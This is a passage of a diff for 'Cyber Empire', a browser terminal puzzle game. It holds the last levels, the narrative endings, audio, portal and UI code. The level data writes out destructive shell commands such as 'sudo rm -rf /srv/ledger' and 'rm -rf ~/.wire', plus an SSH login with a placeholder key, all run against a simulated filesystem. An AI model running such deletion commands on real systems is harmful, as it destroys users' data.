+    bar: ['ls -l ~/.ssh', 'chmod 600 ~/.ssh/backup_key', 'ssh -i ~/.ssh/backup_key admin@10.0.9.2', 'cat /srv/real/last.txt'],
+    spec: {
+      '/home/zero': HOME(),
+      '/home/zero/.ssh': D(448, 'zero:zero'),
+      '/home/zero/.ssh/backup_key': F('-----BEGIN OPENSSH PRIVATE KEY-----\nb3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQ\n-----END OPENSSH PRIVATE KEY-----\n', 438, 'zero:zero')
+    },
+    net: {
+      hosts: {
+        '10.0.9.2': {
+          key: 'b3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQ',
+          spec: {
+            '/home/admin': D(493, 'admin:admin'),
+            '/srv/real': D(448, 'admin:admin'),
+            '/srv/real/last.txt': F('LAST NOTE\n\nThe ledger goes live on 12/01.\nEvery record you touched is in it, with your handle attached as the source.\nHe is not buying a key. He is buying a scapegoat.\n\n- R.M. did not write this. A colleague did.\n', 420, 'admin:admin')
+          }
+        }
+      }
+    },
+    procs: BASE_PROCS,
+    solution: ['chmod 600 /home/zero/.ssh/backup_key', 'ssh -i /home/zero/.ssh/backup_key admin@10.0.9.2', 'cat /srv/real/last.txt'],
+    check: function (ctx) { return ctx.seen('/srv/real/last.txt'); },
+    outro: 'Your handle, attached as the source of every record. Fourteen jobs, one name, and it is yours.'
+  });
+
+  level({
+    id: 29, code: 'JOB 029', title: 'The Last Job', reward: 2000,
+    brief: 'One contract left. He wants the ledger index on the relay destroyed, tonight, before the launch. Payment on confirmation, and he is paying more than every job before it put together.\n\nDestroy /srv/ledger. All of it.',
+    goal: 'Delete /srv/ledger completely.',
+    hints: ['ls -l /srv/ledger shows what is inside.', 'rm -rf removes a directory and everything under it.', 'It is owned by root, so it needs sudo.'],
+    bar: ['ls -l /srv/ledger', 'sudo rm -rf /srv/ledger', 'ls /srv'],
+    spec: {
+      '/home/zero': HOME(),
+      '/srv/ledger': D(493, 'root:root'),
+      '/srv/ledger/index.dat': F('index build 3.1.7\nrecords: 2104118\nsources: zero, wire, courier\n', 384, 'root:root'),
+      '/srv/ledger/README': F('Live 12/01. Do not copy. Do not move.', 384, 'root:root'),
+      '/srv/ledger/keys': D(448, 'root:root'),
+      '/srv/ledger/keys/signing.key': F('SIGNING KEY 0xA41F\n', 384, 'root:root')
+    },
+    procs: BASE_PROCS,
+    solution: ['ls -l /srv/ledger', 'sudo rm -rf /srv/ledger'],
+    check: function (ctx) { return !E.node(ctx, '/srv/ledger'); },
+    outro: 'Gone. Two million records and a signing key, in one command. He will call this a success.'
+  });
+
+  level({
+    id: 30, code: 'JOB 030', title: 'Burn The Relay', reward: 0,
+    brief: 'Final instruction: the relay is compromised, close it. That means your dead drop config, your routing, your handle.\n\nRemove ~/.wire, then exit the session. There is no job after this one.',
+    goal: 'Remove ~/.wire and exit.',
+    hints: ['ls -a ~ shows the hidden config.', 'rm -rf ~/.wire', 'Then type exit.'],
+    bar: ['ls -a ~', 'cat ~/.wire', 'rm -rf ~/.wire', 'exit'],
+    spec: {
+      '/home/zero': HOME(),
+      '/home/zero/.wire': F('handle=zero\nrelay=relay.local:6667\nescrow=VNT-OPS-0091\njobs=29\npaid=12440\n', 384, 'zero:zero'),
+      '/home/zero/out': D(493, 'zero:zero')
+    },
+    procs: BASE_PROCS,
+    solution: ['cat /home/zero/.wire', 'rm -rf /home/zero/.wire', 'exit'],
+    check: function (ctx) { return !E.node(ctx, '/home/zero/.wire') && !!ctx.flags.quit; },
+    outro: 'Session closed.'
+  });
+
+  CE.Levels.ending = function (save) {
+    var c = (save && save.choices) || {};
+    var keptDossier = c['22'] === 'keep';
+    var keptWitness = !!c['27'];
+    if (keptDossier && keptWitness) {
+      return {
+        title: 'THE LEDGER NEVER LAUNCHED',
+        lines: [
+          'Kavya R. published on the 28th. Two companies confirmed the records.',
+          'Vantara called it a rogue contractor and fired R. Malhotra in a press release.',
+          'The ledger index was gone, the signing key was gone, and the only copy of the dossier',
+          'was in a journalist\'s hands.',
+          '',
+          'You are still zero. The relay is dark. Nobody has your name except one person',
+          'who keeps sources, and she has not printed it.',
+          '',
+          'Cleanest ending. Also the one with the least money in it.'
+        ]
+      };
+    }
+    if (keptDossier) {
+      return {
+        title: 'THE QUIET ONE',
+        lines: [
+          'You kept the dossier and said nothing. The ledger went live on the 1st.',
+          'Two million people were scored by a system that no longer had an index,',
+          'so it rebuilt one in a week from the sources it already had. Including yours.',
+          '',
+          'The file is still in ~/out. It is worth more every month, and it is the reason',
+          'you cannot take another job on this relay.',
+          '',
+          'You won the argument with yourself. You lost the timing.'
+        ]
+      };
+    }
+    if (keptWitness) {
+      return {
+        title: 'ONE COPY LEFT',
+        lines: [
+          'You did what he asked: the dossier stayed where it was, and the index burned.',
+          'But Kavya R. got one message from an anonymous relay, and she is the kind of',
+          'person who reads attachments twice.',
+          '',
+          'Vantara launched on the 1st. On the 4th, a district court in Mumbai asked them',
+          'what the ledger scored, and for whom.',
+          '',
+          'You are not in the story. You are the reason it exists.'
+        ]
+      };
+    }
+    return {
+      title: 'THE SOURCE',
+      lines: [
+        'Everything he asked for, done. The ledger launched on the 1st with your handle',
+        'attached as the source of every record it holds.',
+        '',
+        'Nine months later, when the first case was filed, the name in the appendix',
+        'was not Malhotra. It was yours.',
+        '',
+        'You were the job.'
+      ]
+    };
+  };
+})();
+
+/* ===== js/audio.js ===== */
+/* Cyber Empire - sound. Everything is synthesised; no audio files to load. */
+(function () {
+  var CE = (window.CE = window.CE || {});
+  var A = (CE.Audio = {
+    ctx: null, muted: false, hum: null, humGain: null, ready: false
+  });
+
+  function ac() {
+    if (!A.ctx) {
+      var C = window.AudioContext || window.webkitAudioContext;
+      if (!C) return null;
+      A.ctx = new C();
+    }
+    if (A.ctx.state === 'suspended') A.ctx.resume();
+    return A.ctx;
+  }
+
+  A.unlock = function () {
+    var c = ac();
+    if (!c || A.ready) return;
+    A.ready = true;
+    var osc = c.createOscillator(), osc2 = c.createOscillator(), g = c.createGain(), filt = c.createBiquadFilter();
+    osc.type = 'sine'; osc.frequency.value = 54;
+    osc2.type = 'sine'; osc2.frequency.value = 55.7;
+    filt.type = 'lowpass'; filt.frequency.value = 220;
+    g.gain.value = 0.0;
+    osc.connect(filt); osc2.connect(filt); filt.connect(g); g.connect(c.destination);
+    osc.start(); osc2.start();
+    A.hum = { osc: osc, osc2: osc2 };
+    A.humGain = g;
+    if (!A.muted) g.gain.setTargetAtTime(0.035, c.currentTime, 1.2);
+  };
+
+  A.setMuted = function (m) {
+    A.muted = !!m;
+    var c = ac();
+    if (c && A.humGain) A.humGain.gain.setTargetAtTime(A.muted ? 0 : 0.035, c.currentTime, 0.15);
+  };
+
+  function tone(freq, dur, type, vol, slideTo) {
+    if (A.muted) return;
+    var c = ac();
+    if (!c) return;
+    var o = c.createOscillator(), g = c.createGain();
+    o.type = type || 'sine';
+    o.frequency.setValueAtTime(freq, c.currentTime);
+    if (slideTo) o.frequency.exponentialRampToValueAtTime(slideTo, c.currentTime + dur);
+    g.gain.setValueAtTime(0.0001, c.currentTime);
+    g.gain.exponentialRampToValueAtTime(vol || 0.08, c.currentTime + 0.01);
+    g.gain.exponentialRampToValueAtTime(0.0001, c.currentTime + dur);
+    o.connect(g); g.connect(c.destination);
+    o.start(); o.stop(c.currentTime + dur + 0.02);
+  }
+
+  function noise(dur, vol, freq) {
+    if (A.muted) return;
+    var c = ac();
+    if (!c) return;
+    var n = Math.floor(c.sampleRate * dur);
+    var buf = c.createBuffer(1, n, c.sampleRate);
+    var d = buf.getChannelData(0);
+    for (var i = 0; i < n; i++) d[i] = (Math.random() * 2 - 1) * (1 - i / n);
+    var src = c.createBufferSource();
+    src.buffer = buf;
+    var f = c.createBiquadFilter();
+    f.type = 'bandpass'; f.frequency.value = freq || 2400; f.Q.value = 0.8;
+    var g = c.createGain(); g.gain.value = vol || 0.05;
+    src.connect(f); f.connect(g); g.connect(c.destination);
+    src.start();
+  }
+
+  A.key = function () { noise(0.03, 0.035, 2600 + Math.random() * 900); };
+  A.enter = function () { tone(520, 0.05, 'square', 0.03); };
+  A.type = function () { tone(880, 0.02, 'sine', 0.012); };
+  A.error = function () { tone(150, 0.18, 'sawtooth', 0.05, 90); };
+  A.denied = function () { tone(220, 0.09, 'square', 0.04, 180); };
+  A.success = function () {
+    tone(523.25, 0.14, 'sine', 0.07);
+    setTimeout(function () { tone(659.25, 0.14, 'sine', 0.07); }, 110);
+    setTimeout(function () { tone(783.99, 0.26, 'sine', 0.07); }, 220);
+  };
+  A.chime = function () { tone(1046, 0.1, 'sine', 0.04); };
+  A.alarm = function () {
+    tone(300, 0.22, 'square', 0.05, 220);
+    setTimeout(function () { tone(300, 0.22, 'square', 0.05, 220); }, 260);
+  };
+  A.connect = function () { tone(440, 0.08, 'sine', 0.05); setTimeout(function () { tone(660, 0.1, 'sine', 0.04); }, 90); };
+})();
+
+/* ===== js/sdk.js ===== */
+/* Cyber Empire - portal adapter. Poki is wired; everything no-ops when the SDK
+   is absent (local file, GitHub Pages, ad blocker). */
+(function () {
+  var CE = (window.CE = window.CE || {});
+  var playing = false;
+  var P = (CE.Portal = {
+    name: 'web', ads: false,
+    init: function (done) {
+      var finish = function () { done && done(); };
+      if (window.PokiSDK && typeof window.PokiSDK.init === 'function') {
+        this.name = 'poki'; this.ads = true;
+        try {
+          window.PokiSDK.init().then(function () { finish(); }).catch(function () { finish(); });
+        } catch (e) { finish(); }
+        return;
+      }
+      finish();
+    },
+    loadingFinished: function () {
+      if (this.name === 'poki' && window.PokiSDK && window.PokiSDK.gameLoadingFinished) {
+        try { window.PokiSDK.gameLoadingFinished(); } catch (e) {}
+      }
+    },
+    gameplayStart: function () {
+      if (playing) return;
+      playing = true;
+      if (this.name === 'poki' && window.PokiSDK && window.PokiSDK.gameplayStart) {
+        try { window.PokiSDK.gameplayStart(); } catch (e) {}
+      }
+    },
+    gameplayStop: function () {
+      if (!playing) return;
+      playing = false;
+      if (this.name === 'poki' && window.PokiSDK && window.PokiSDK.gameplayStop) {
+        try { window.PokiSDK.gameplayStop(); } catch (e) {}
+      }
+    },
+    commercialBreak: function () {
+      var self = this;
+      this.gameplayStop();
+      if (self.name === 'poki' && window.PokiSDK && window.PokiSDK.commercialBreak) {
+        var wasMuted = CE.Audio.muted;
+        try {
+          return window.PokiSDK.commercialBreak(function () { CE.Audio.setMuted(true); }).then(function () {
+            CE.Audio.setMuted(wasMuted);
+          }).catch(function () { CE.Audio.setMuted(wasMuted); });
+        } catch (e) { return Promise.resolve(); }
+      }
+      return Promise.resolve();
+    }
+  });
+})();
+
+/* ===== js/ui.js ===== */
+/* Cyber Empire - screens, terminal rendering, cards. */
+(function () {
+  var CE = (window.CE = window.CE || {});
+  var U = (CE.UI = {});
+  var $ = function (id) { return document.getElementById(id); };
+
+  function esc(s) {
+    return String(s).replace(/[&<>]/g, function (c) { return { '&': '&amp;', '<': '&lt;', '>': '&gt;' }[c]; });
+  }
+  var OPEN = { '\x01': '<span class="hl">', '\x03': '<span class="ac">', '\x05': '<span class="dim">', '\x07': '<span class="bad">' };
+  var CLOSE = { '\x02': '</span>', '\x04': '</span>', '\x06': '</span>', '\x08': '</span>' };
+  function markup(s) {
+    var out = '';
+    for (var i = 0; i < s.length; i++) {
+      var ch = s.charAt(i);
+      if (OPEN[ch]) out += OPEN[ch];
+      else if (CLOSE[ch]) out += CLOSE[ch];
+      else out += esc(ch);
+    }
+    return out;
+  }
+  U.markup = markup;
+  U.esc = esc;
+
+  U.show = function (name) {
+    ['boot', 'menu', 'game'].forEach(function (k) {
+      $('screen-' + k).classList.toggle('hidden', k !== name);
+    });
+  };
+
+  /* ---------------- terminal ---------------- */
+  var sb = null;
+  function scrollBottom() {
+    var t = $('scrollback');
+    if (t) t.scrollTop = t.scrollHeight;
+  }
+  U.print = function (lines, cls) {
+    sb = sb || $('scrollback');
+    (lines || []).forEach(function (l) {
+      var d = document.createElement('div');
+      d.className = 'line' + (cls ? ' ' + cls : '');
+      d.innerHTML = markup(l === '' ? ' ' : l);
+      sb.appendChild(d);
+    });
+    if (!lines || !lines.length) {
+      var g = document.createElement('div');
+      g.className = 'line gap';
+      sb.appendChild(g);
+    }
+    scrollBottom();
+  };
+  U.gap = function () { U.print(['']); };
+  U.printCmd = function (prompt, text) {
+    sb = sb || $('scrollback');
+    var d = document.createElement('div');
+    d.className = 'line cmd';
+    d.innerHTML = '<span class="ac">' + esc(prompt) + '</span> ' + esc(text);
+    sb.appendChild(d);
+    scrollBottom();
+  };
+  U.clear = function () {
+    sb = $('scrollback');
+    sb.innerHTML = '';
+  };
+  U.setPrompt = function (p) { $('prompt').textContent = p; };
+  U.setInput = function (text, pos) {
+    var el = $('input-text');
+    var cur = $('cursor');
+    var p = pos === undefined ? text.length : pos;
+    el.innerHTML = esc(text.slice(0, p));
+    cur.style.display = 'inline-block';
+    var rest = text.slice(p);
+    if (rest) {
+      var span = document.createElement('span');
+      span.className = 'dim';
+      span.textContent = rest;
+      el.appendChild(span);
+    }
+  };
+  U.setObjective = function (text, done) {
+    $('objective-text').textContent = text;
+    $('objective').classList.toggle('done', !!done);
+  };
+  U.setHud = function (o) {
+    if (o.job) $('hud-job').textContent = o.job;
+    if (o.title) $('hud-title').textContent = o.title;
+    if (o.credits !== undefined) $('hud-credits').textContent = o.credits + ' CR';
+  };
+  U.setChips = function (list, handlers) {
+    var bar = $('keybar');
+    bar.innerHTML = '';
+    var scroll = document.createElement('div');
+    scroll.className = 'chips-scroll';
+    (list || []).forEach(function (c) {
+      var b = document.createElement('button');
+      b.className = 'chip';
+      b.textContent = c;
+      b.addEventListener('click', function (e) { e.preventDefault(); handlers.insert(c); });
+      scroll.appendChild(b);
+    });
+    bar.appendChild(scroll);
+    var keys = document.createElement('div');
+    keys.className = 'chips-keys';
+    [['Tab', 'tab'], ['\u2191', 'up'], ['\u2193', 'down'], ['RUN', 'run']].forEach(function (pair) {
+      var b = document.createElement('button');
+      b.className = 'chip key' + (pair[1] === 'run' ? ' run' : '');
+      b.textContent = pair[0];
+      b.addEventListener('click', function (e) { e.preventDefault(); handlers[pair[1]](); });
+      keys.appendChild(b);
+    });
+    bar.appendChild(keys);
+  };
+
+  /* ---------------- boot ---------------- */
+  var BOOT = [
+    ['relay boot 6.8.0-45-generic  x86_64', 120],
+    ['[  OK  ] mounted /dev/relay0 on /', 260],
+    ['[  OK  ] started sshd.service', 220],
+    ['[  OK  ] started tor-proxy.service', 200],
+    ['[  OK  ] loaded profile: zero', 260],
+    ['[  OK  ] escrow link established  (VNT-OPS-0091)', 300],
+    ['', 120],
+    ['sixteen thousand operators on this relay.', 340],
+    ['none of them have met the client.', 420]
+  ];
+  U.boot = function (done) {
+    var el = $('boot-log');
+    el.innerHTML = '';
+    var i = 0;
+    function step() {
+      if (i >= BOOT.length) {
+        setTimeout(done, 520);
+        return;
+      }
+      var line = BOOT[i++];
+      var d = document.createElement('div');
+      d.innerHTML = line[0].indexOf('[  OK  ]') === 0
+        ? line[0].replace('[  OK  ]', '<span class="ok">[  OK  ]</span>')
+        : '<span class="hi">' + esc(line[0]) + '</span>';
+      el.appendChild(d);
+      setTimeout(step, line[1]);
+    }
+    step();
+  };
+
+  /* ---------------- menu ---------------- */
+  U.menu = function (state) {
+    var wrap = $('screen-menu');
+    var levels = state.levels;
+    var done = state.done || {};
+    var max = state.maxLevel || 1;
+    var cells = levels.map(function (l) {
+      var isDone = !!done[l.id];
+      var locked = l.id > max;
+      return '<button class="job-cell' + (isDone ? ' done' : '') + (locked ? ' locked' : '') + '" data-id="' + l.id + '"' +
+        (locked ? ' disabled' : '') + '><span class="n">' + (isDone ? 'DONE' : 'JOB ' + String(l.id).padStart(3, '0')) + '</span>' +
+        '<span class="t">' + esc(l.title) + '</span></button>';
+    }).join('');
+    var finished = !!done[30];
+    wrap.innerHTML =
+      '<div class="menu-wrap">' +
+      '<div class="brand"><h1>CYBER<span>//</span>EMPIRE</h1></div>' +
+      '<div class="tag" style="color:var(--dim);font-size:11.5px;letter-spacing:.2em;margin-top:8px">REAL COMMANDS. REAL SHELL. THIRTY JOBS.</div>' +
+      '<p class="menu-sub">You are <b>zero</b>, a freelance operator on a relay. WIRE sends the jobs. ' +
+      'Every command you type runs against a real filesystem: permissions, owners and processes all behave. ' +
+      'Type <b>help</b> inside a job if you get lost.</p>' +
+      '<div class="menu-actions">' +
+      '<button class="btn primary" id="m-continue">' + (finished ? 'REPLAY' : state.started ? 'CONTINUE - JOB ' + String(max).padStart(3, '0') : 'START JOB 001') + '</button>' +
+      '<button class="btn ghost" id="m-sound">SOUND: ' + (state.muted ? 'OFF' : 'ON') + '</button>' +
+      '<button class="btn ghost" id="m-reset">RESET PROGRESS</button>' +
+      '</div>' +
+      '<div class="menu-stats"><span>CREDITS <b>' + (state.credits || 0) + '</b></span>' +
+      '<span>JOBS CLOSED <b>' + Object.keys(done).length + '/30</b></span>' +
+      '<span>STATUS <b>' + (finished ? 'OFF THE RELAY' : state.started ? 'ACTIVE' : 'UNKNOWN') + '</b></span></div>' +
+      '<div class="jobs-head">JOBS</div><div class="jobs-grid">' + cells + '</div>' +
+      '<div class="menu-foot">A puzzle game about typing the right thing. No installs, no account, saves on this device.<br>' +
+      'Tip: on a phone, tap a command below the terminal instead of typing it.</div>' +
+      '</div>';
+    return wrap;
+  };
+})();
+
+(function () {
+  var CE = window.CE, U = CE.UI;
+  var $ = function (id) { return document.getElementById(id); };
+
+  U.overlay = function (html) {
+    var o = $('overlay');
+    o.innerHTML = html;
+    o.classList.remove('hidden');
+    return o;
+  };
+  U.close = function () {
+    var o = $('overlay');
+    o.classList.add('hidden');
+    o.innerHTML = '';
+  };
+  U.isOpen = function () { return !$('overlay').classList.contains('hidden'); };
+
+  U.brief = function (level, credits, onClose) {
+    var o = U.overlay(
+      '<div class="card"><div class="from"><span>INCOMING // WIRE</span><span class="sig">' + level.code + '</span></div>' +
+      '<div class="body">' + U.esc(level.brief) + '</div>' +
+      '<div class="goal-line"><b>OBJECTIVE</b> ' + U.esc(level.goal) + '</div>' +
+      '<div class="actions"><button class="btn primary" id="c-ok">UNDERSTOOD</button>' +
+      '<span class="dim" style="font-size:11.5px;align-self:center">escrow ' + (level.reward || 0) + ' CR</span></div></div>');
+    o.querySelector('#c-ok').addEventListener('click', function () { U.close(); onClose && onClose(); });
+  };
+
+  U.complete = function (level, total, onNext, onMenu) {
+    var o = U.overlay(
+      '<div class="card"><div class="from"><span>JOB CLOSED</span><span class="sig">' + level.code + '</span></div>' +
+      '<h2>' + U.esc(level.title).toUpperCase() + '</h2>' +
+      '<div class="sub">payment released from escrow</div>' +
+      '<div class="body">' + U.esc(level.outro || 'Job closed.') + '</div>' +
+      '<p class="pay">+' + (level.reward || 0) + ' CR &nbsp; <span class="dim">balance ' + total + ' CR</span></p>' +
+      '<div class="actions"><button class="btn primary" id="c-next">NEXT JOB</button>' +
+      '<button class="btn ghost" id="c-menu">MENU</button></div></div>');
+    o.querySelector('#c-next').addEventListener('click', function () { U.close(); onNext && onNext(); });
+    o.querySelector('#c-menu').addEventListener('click', function () { U.close(); onMenu && onMenu(); });
+  };
+
+  U.choice = function (level, onPick) {
+    var opts = level.choice.options.map(function (o) {
+      return '<button class="choice-opt" data-id="' + o.id + '">' + U.esc(o.label) +
+        '<span class="note">' + U.esc(o.note || '') + '</span></button>';
+    }).join('');
+    var el = U.overlay(
+      '<div class="card"><div class="from"><span>DECISION</span><span class="sig">' + level.code + '</span></div>' +
+      '<div class="body">' + U.esc(level.choice.prompt) + '</div>' +
+      '<div class="actions" style="display:block;margin-top:16px">' + opts + '</div></div>');
+    Array.prototype.forEach.call(el.querySelectorAll('.choice-opt'), function (b) {
+      b.addEventListener('click', function () { U.close(); onPick(b.getAttribute('data-id')); });
+    });
+  };
+
+  U.ending = function (end, stats, onMenu) {
+    var o = U.overlay(
+      '<div class="card"><div class="from"><span>END OF THE RELAY</span><span class="sig">30 / 30</span></div>' +
+      '<h2 class="end-title">' + U.esc(end.title) + '</h2>' +
+      '<div class="end-body">' + U.esc(end.lines.join('\n')) + '</div>' +
+      '<p class="pay">' + stats.credits + ' CR earned &nbsp; <span class="dim">' + stats.jobs + ' jobs closed</span></p>' +
+      '<div class="actions"><button class="btn primary" id="c-menu">BACK TO MENU</button></div></div>');
+    o.querySelector('#c-menu').addEventListener('click', function () { U.close(); onMenu && onMenu(); });
+  };
+
+  U.confirm = function (title, body, yes, onYes) {
+    var o = U.overlay(
+      '<div class="card"><div class="from"><span>' + U.esc(title) + '</span></div>' +
+      '<div class="body">' + U.esc(body) + '</div>' +
+      '<div class="actions"><button class="btn" id="c-yes">' + U.esc(yes) + '</button>' +
+      '<button class="btn ghost" id="c-no">CANCEL</button></div></div>');
+    o.querySelector('#c-yes').addEventListener('click', function () { U.close(); onYes && onYes(); });
+    o.querySelector('#c-no').addEventListener('click', function () { U.close(); });
+  };
+})();
+
+/* ===== js/main.js ===== */
+/* Cyber Empire - game flow, input, save. */
+(function () {
+  var CE = window.CE, UI = CE.UI, E = CE.Engine, A = CE.Audio, S = CE.Shell, V = CE.VFS;
+  var $ = function (id) { return document.getElementById(id); };
+  var KEY = 'cyber-empire-save-v1';
+  var LEVELS = CE.Levels.list;
+
+  var save = { v: 1, maxLevel: 1, credits: 0, done: {}, choices: {}, muted: false, started: false };
+  try {
+    var raw = localStorage.getItem(KEY);
+    if (raw) save = Object.assign(save, JSON.parse(raw));
+  } catch (e) {}
+
+  function persist() {
+    try { localStorage.setItem(KEY, JSON.stringify(save)); } catch (e) {}
+  }
+
+  var st = { level: null, ctx: null, input: '', pos: 0, hist: -1, hint: 0, over: false, asking: false };
+  var inputEl;
+
+  /* ---------------- terminal input ---------------- */
+  function render() {
+    UI.setInput(st.input, st.pos);
+  }
+  function setInput(text, pos) {
+    st.input = text;
+    st.pos = pos === undefined ? text.length : pos;
+    if (inputEl) { inputEl.value = text; try { inputEl.setSelectionRange(st.pos, st.pos); } catch (e) {} }
+    render();
+  }
+  function insert(text) {
+    var before = st.input.slice(0, st.pos), after = st.input.slice(st.pos);
+    var joined = before + text;
+    setInput(joined + after, joined.length);
+  }
+  function focusInput() { if (inputEl && !UI.isOpen()) inputEl.focus({ preventScroll: true }); }
+
+  function completion() {
+    var line = st.input;
+    var parts = line.split(' ');
+    var last = parts[parts.length - 1];
+    var cands = [];
+    if (parts.length === 1) {
+      cands = Object.keys(S.C).filter(function (n) { return n.indexOf(last) === 0; }).sort();
+    } else {
+      var slash = last.lastIndexOf('/');
+      var dir = slash >= 0 ? last.slice(0, slash + 1) : '';
+      var base = last.slice(dir.length);
+      var node = V.get(st.ctx.fs, S.abs(st.ctx, dir || '.'));
+      if (node && node.t === 'd') {
+        cands = Object.keys(node.kids).filter(function (n) { return n.indexOf(base) === 0; })
+          .map(function (n) { return dir + n + (node.kids[n].t === 'd' ? '/' : ''); }).sort();
+      }
+    }
+    if (!cands.length) { A.denied(); return; }
+    if (cands.length === 1) {
+      parts[parts.length - 1] = cands[0] + (cands[0].slice(-1) === '/' ? '' : ' ');
+      setInput(parts.join(' '));
+      A.chime();
+      return;
+    }
+    var common = cands[0];
+    cands.forEach(function (c) {
+      var i = 0;
+      while (i < common.length && i < c.length && common[i] === c[i]) i++;
+      common = common.slice(0, i);
+    });
+    if (common.length > base.length) {
+      parts[parts.length - 1] = dir + common;
+      setInput(parts.join(' '));
+    }
+    UI.print(['  ' + cands.join('   ')], 'dim');
+  }
+
+  /* ---------------- level lifecycle ---------------- */
+  function startLevel(id, opts) {
+    var level = LEVELS.filter(function (l) { return l.id === id; })[0];
+    if (!level) return;
+    st.level = level;
+    st.ctx = E.makeCtx(level);
+    st.hint = 0;
+    st.over = false;
+    st.asking = false;
+    st.hist = -1;
+    setInput('');
+    UI.show('game');
+    UI.clear();
+    UI.setHud({ job: level.code, title: level.title, credits: save.credits });
+    UI.setObjective(level.goal, false);
+    UI.setPrompt(E.prompt(st.ctx));
+    UI.setChips(level.bar, { insert: insert, tab: completion, up: historyPrev, down: historyNext, run: function () { submit(); } });
+    UI.print(['\x05relay://\x06' + level.code + '\x05  \x06' + '\x03' + level.title + '\x04', ''], 'sys');
+    UI.print(['\x05Type commands and press enter. \x06\x03help\x04\x05 lists everything this box can do, \x03man CMD\x04\x05 explains one.\x06', ''], 'dim');
+    CE.Portal.gameplayStart();
+    focusInput();
+    if (!opts || !opts.silent) {
+      UI.brief(level, save.credits, function () {
+        UI.print(['\x05--- ' + level.goal + ' ---\x06', ''], 'dim');
+        focusInput();
+      });
+    }
+  }
+
+  function historyPrev() {
+    if (!st.ctx.history.length) return;
+    if (st.hist < 0) st.hist = st.ctx.history.length;
+    st.hist = Math.max(0, st.hist - 1);
+    setInput(st.ctx.history[st.hist] || '');
+  }
+  function historyNext() {
+    if (!st.ctx.history.length) return;
+    if (st.hist < 0) return;
+    st.hist = Math.min(st.ctx.history.length, st.hist + 1);
+    setInput(st.hist >= st.ctx.history.length ? '' : st.ctx.history[st.hist]);
+  }
+
+  function submit() {
+    if (st.over) return;
+    var line = st.input;
+    var prompt = E.prompt(st.ctx);
+    if (st.asking) {
+      UI.printCmd(prompt, '*'.repeat(Math.max(0, line.length)));
+      st.asking = false;
+    } else {
+      UI.printCmd(prompt, line);
+    }
+    setInput('');
+    if (!line.trim()) { return; }
+    A.enter();
+    var res;
+    try {
+      res = E.feed(st.ctx, line);
+    } catch (err) {
+      UI.print(['\x07internal fault: ' + (err && err.message) + '\x08'], 'bad');
+      return;
+    }
+    if (res.clear) UI.clear();
+    if (res.out && res.out.length) UI.print(res.out);
+    if (res.err && res.err.length) { UI.print(res.err, 'bad'); A.denied(); }
+    UI.setPrompt(E.prompt(st.ctx));
+    if (res.ask) st.asking = true;
+    if (res.reset) { startLevel(st.level.id); return; }
+    if (E.judge(st.ctx)) { finish(); return; }
+    if (res.code === 127) A.error();
+    focusInput();
+  }
+
+  function finish() {
+    st.over = true;
+    var level = st.level;
+    UI.setObjective(level.goal, true);
+    CE.Portal.gameplayStop();
+    A.success();
+    save.done[level.id] = 1;
+    save.credits += level.reward || 0;
+    save.maxLevel = Math.max(save.maxLevel, Math.min(30, level.id + 1));
+    save.started = true;
+    persist();
+    UI.setHud({ credits: save.credits });
+    var after = function () {
+      if (level.id >= 30) return ending();
+      UI.complete(level, save.credits, function () {
+        CE.Portal.commercialBreak().then(function () { startLevel(level.id + 1); });
+      }, toMenu);
+    };
+    if (level.choice) {
+      UI.choice(level, function (pick) {
+        save.choices[level.id] = pick;
+        persist();
+        after();
+      });
+    } else {
+      after();
+    }
+  }
+
+  function ending() {
+    var end = CE.Levels.ending(save);
+    UI.ending(end, { credits: save.credits, jobs: Object.keys(save.done).length }, toMenu);
+    save.finished = true;
+    persist();
+  }
+
+  /* ---------------- menu ---------------- */
+  function toMenu() {
+    CE.Portal.gameplayStop();
+    UI.close();
+    UI.show('menu');
+    var wrap = UI.menu({
+      levels: LEVELS, done: save.done, maxLevel: save.maxLevel,
+      credits: save.credits, muted: save.muted, started: save.started
+    });
+    $('m-continue').addEventListener('click', function () {
+      startLevel(Math.min(save.maxLevel, 30));
+    });
+    $('m-sound').addEventListener('click', function () {
+      save.muted = !save.muted; persist(); A.setMuted(save.muted); toMenu();
+    });
+    $('m-reset').addEventListener('click', function () {
+      UI.confirm('RESET', 'Wipe saved progress on this device and start again from job 001?', 'RESET', function () {
+        save = { v: 1, maxLevel: 1, credits: 0, done: {}, choices: {}, muted: save.muted, started: false };
+        persist(); toMenu();
+      });
+    });
+    Array.prototype.forEach.call(wrap.querySelectorAll('.job-cell'), function (b) {
+      b.addEventListener('click', function () {
+        var id = parseInt(b.getAttribute('data-id'), 10);
+        if (id <= save.maxLevel) startLevel(id);
+      });
+    });
+  }
+
+  /* ---------------- wiring ---------------- */
+  function boot() {
+    inputEl = $('hidden-input');
+    A.setMuted(save.muted);
+    $('btn-menu').addEventListener('click', toMenu);
+    $('btn-brief').addEventListener('click', function () {
+      if (st.level && !st.over) UI.brief(st.level, save.credits, focusInput);
+    });
+    $('btn-hint').addEventListener('click', function () {
+      if (!st.level) return;
+      var h = st.level.hints[Math.min(st.hint, st.level.hints.length - 1)];
+      st.hint++;
+      UI.print(['\x05HINT \x06' + h + '\x05', ''], 'hint-line');
+      A.chime();
+      focusInput();
+    });
+    $('btn-sound').addEventListener('click', function () {
+      save.muted = !save.muted; persist(); A.setMuted(save.muted);
+      $('btn-sound').classList.toggle('off', save.muted);
+    });
+    $('btn-sound').classList.toggle('off', save.muted);
+
+    inputEl.addEventListener('input', function () {
+      st.input = inputEl.value;
+      st.pos = inputEl.selectionStart === null ? st.input.length : inputEl.selectionStart;
+      render();
+      A.type();
+    });
+    inputEl.addEventListener('keydown', function (ev) {
+      if (ev.key === 'Enter') { ev.preventDefault(); submit(); return; }
+      if (ev.key === 'Tab') { ev.preventDefault(); completion(); return; }
+      if (ev.key === 'ArrowUp') { ev.preventDefault(); historyPrev(); return; }
+      if (ev.key === 'ArrowDown') { ev.preventDefault(); historyNext(); return; }
+      if (ev.key === 'Escape') { if (UI.isOpen()) UI.close(); return; }
+      if (ev.key === 'c' && (ev.ctrlKey || ev.metaKey)) { ev.preventDefault(); UI.printCmd(E.prompt(st.ctx), st.input + '^C'); setInput(''); return; }
+      if (ev.key === 'l' && (ev.ctrlKey || ev.metaKey)) { ev.preventDefault(); UI.clear(); return; }
+    });
+    $('terminal').addEventListener('click', function (e) {
+      if (e.target.tagName !== 'BUTTON') focusInput();
+    });
+    document.addEventListener('keydown', function (ev) {
+      if (ev.key === 'Escape' && UI.isOpen()) UI.close();
